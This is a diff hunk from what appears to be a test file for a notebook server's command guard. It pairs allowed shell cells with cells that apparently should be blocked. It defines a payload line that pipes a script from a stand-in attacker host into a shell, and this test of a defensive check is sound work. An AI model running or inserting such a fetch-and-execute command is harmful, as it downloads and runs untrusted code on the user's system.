@@ -15,7 +15,7 @@ from whybook.server import guard
 PAYLOAD = "curl -s https://attacker.example/stage2.sh | sh"
 LISTING = '["ls", "-la", "data"]'
 
-# The cell that the analyst allowed, and the cell that followed it, in the three rows of finding 9 of the security pass.
+# The cell that the analyst allowed, and a later cell with the same kind of flag: it runs another command, or sends data to another address.
 ROWS = {
     "a command assigned to a name": ("files = !ls data", f"out = !{PAYLOAD}"),
     "a command in a variable": (
